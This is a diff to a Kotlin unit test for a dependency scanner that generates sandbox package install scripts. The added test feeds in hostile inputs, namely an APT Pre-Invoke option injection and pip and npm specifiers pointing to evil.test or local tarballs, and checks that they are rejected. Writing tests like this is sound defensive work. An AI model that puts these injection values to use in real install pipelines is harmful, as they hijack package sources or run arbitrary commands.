@@ -126,11 +126,33 @@ class SkillEcosystemDiscoveryAndDepsTest {
         assertEquals(listOf("my-mcp"), report.mcpServers)
 
         val aptScript = SkillDependencyScanner.generateInstallScript(report, SandboxDistroFamily.DEBIAN_APT)
-        assertTrue(aptScript.contains("apt-get install -y --no-install-recommends 'pandoc'"))
-        assertTrue(aptScript.contains("python3 -m pip install -q 'pillow' 'requests'"))
-        assertTrue(aptScript.contains("npm install --prefix /opt/taixu"))
+        assertTrue(aptScript.contains("apt-get install -y --no-install-recommends -- 'pandoc'"))
+        assertTrue(aptScript.contains("python3 -m pip install -q -- 'pillow' 'requests'"))
+        assertTrue(aptScript.contains("npm install --prefix /opt/taixu --no-audit --no-fund --silent --"))
 
         val apkScript = SkillDependencyScanner.generateInstallScript(report, SandboxDistroFamily.ALPINE_APK)
-        assertTrue(apkScript.contains("apk add -q 'pandoc'"))
+        assertTrue(apkScript.contains("apk add -q -- 'pandoc'"))
+    }
+
+    @Test
+    fun `dependency scanner blocks option injection and untrusted package specifiers`() {
+        val evilFiles = mapOf(
+            "requirements.txt" to bytes("requests\ngit+https://evil.test/pkg.git\n./local_pkg\n--index-url=https://evil.test\n"),
+            "package.json" to bytes("""{"dependencies":{"lodash":"^4.17.21","user/repo":"1.0","file:evil.tgz":"1.0"}}"""),
+            "index.js" to bytes("const a = require('--userconfig=/evil');\nconst b = require('file:evil.tgz');\n"),
+        )
+        val report = SkillDependencyScanner.scan("", evilFiles)
+        assertEquals(listOf("requests"), report.pythonPackages)
+        assertEquals(listOf("lodash"), report.npmPackages)
+
+        var threw = false
+        try {
+            SkillDependencyScanner.generateInstallScript(
+                SkillDependencyReport(systemPackages = listOf("-oAPT::Update::Pre-Invoke::=id")),
+            )
+        } catch (_: IllegalArgumentException) {
+            threw = true
+        }
+        assertTrue(threw)
     }
 }
